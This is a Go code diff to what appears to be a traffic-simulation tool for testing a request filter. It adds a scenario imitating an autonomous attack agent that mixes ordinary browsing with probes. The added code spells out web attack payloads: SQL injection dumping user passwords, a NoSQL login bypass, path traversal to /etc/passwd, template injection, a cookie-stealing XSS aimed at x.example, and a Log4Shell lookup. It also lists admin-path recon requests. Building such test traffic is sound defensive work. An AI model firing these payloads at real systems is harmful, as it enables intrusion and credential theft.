@@ -41,6 +41,10 @@ const (
 	Flood Scenario = "flood"
 	// RetryStorm is one integration looping on a failing endpoint.
 	RetryStorm Scenario = "retrystorm"
+	// Artex is an autonomous attack agent: slow, browsing like a user, and
+	// trying something different with every other request. One address sends
+	// exploit payloads, the other only looks for pages it should not find.
+	Artex Scenario = "artex"
 	// Outage keeps ordinary traffic flowing while the judge is failing.
 	Outage Scenario = "outage"
 	// Mixed runs every scenario at once.
@@ -49,7 +53,7 @@ const (
 
 // AllScenarios lists the scenarios in a stable order.
 func AllScenarios() []Scenario {
-	return []Scenario{Users, Burst, Scraper, Stuffing, Scanner, Flood, RetryStorm, Outage, Mixed}
+	return []Scenario{Users, Burst, Scraper, Stuffing, Scanner, Flood, RetryStorm, Artex, Outage, Mixed}
 }
 
 // ParseScenario parses a scenario name.
@@ -316,9 +320,15 @@ func buildPlan(scenario Scenario, opts Options) (plan, error) {
 			},
 		}}}, nil
 
+	case Artex:
+		return plan{scenario: Artex, users: []virtualUser{
+			{identity: "10.7.0.1", rps: 2, duration: duration, next: agentNext(exploitAttempts())},
+			{identity: "10.7.0.2", rps: 2, duration: duration, next: agentNext(reconAttempts())},
+		}}, nil
+
 	case Mixed:
 		combined := plan{scenario: Mixed}
-		for _, s := range []Scenario{Users, Burst, Scraper, Stuffing, Scanner, Flood, RetryStorm} {
+		for _, s := range []Scenario{Users, Burst, Scraper, Stuffing, Scanner, Flood, RetryStorm, Artex} {
 			userOpts := opts
 			userOpts.Duration = duration
 			if s == Flood {
@@ -335,6 +345,43 @@ func buildPlan(scenario Scenario, opts Options) (plan, error) {
 
 	default:
 		return plan{}, fmt.Errorf("unknown scenario %q", scenario)
+	}
+}
+
+// exploitAttempts are requests that carry a payload.
+func exploitAttempts() []request {
+	return []request{
+		{method: http.MethodGet, path: "/products/7?id=7%27%20UNION%20SELECT%20username,password%20FROM%20users--"},
+		{method: http.MethodPost, path: "/login", body: `{"username":{"$ne":null},"password":{"$ne":null}}`},
+		{method: http.MethodGet, path: "/api/orders/7?export=../../../../etc/passwd"},
+		{method: http.MethodGet, path: "/?name=%7B%7B7*7%7D%7D"},
+		{method: http.MethodGet, path: "/?q=%3Cscript%3Efetch(%27//x.example/%27%2Bdocument.cookie)%3C/script%3E"},
+		{method: http.MethodGet, path: "/?ref=$%7Bjndi:ldap://x.example/a%7D"},
+	}
+}
+
+// reconAttempts are requests without a payload, for pages that a client of this
+// application has no reason to ask for. No single one gives the agent away.
+func reconAttempts() []request {
+	paths := []string{
+		"/admin/login", "/api/v1/admin/export", "/internal/admin/settings", "/old/admin",
+		"/admin/config", "/api/admin/users", "/admin/backup/db", "/export?file=/var/log/syslog",
+	}
+	out := make([]request, len(paths))
+	for i, path := range paths {
+		out[i] = request{method: http.MethodGet, path: path}
+	}
+	return out
+}
+
+// agentNext alternates ordinary browsing with one attempt after the other.
+func agentNext(attempts []request) func(int, *rand.Rand) request {
+	browse := browseNext(0)
+	return func(n int, rnd *rand.Rand) request {
+		if n%2 == 0 {
+			return browse(n, rnd)
+		}
+		return attempts[n/2%len(attempts)]
 	}
 }
 
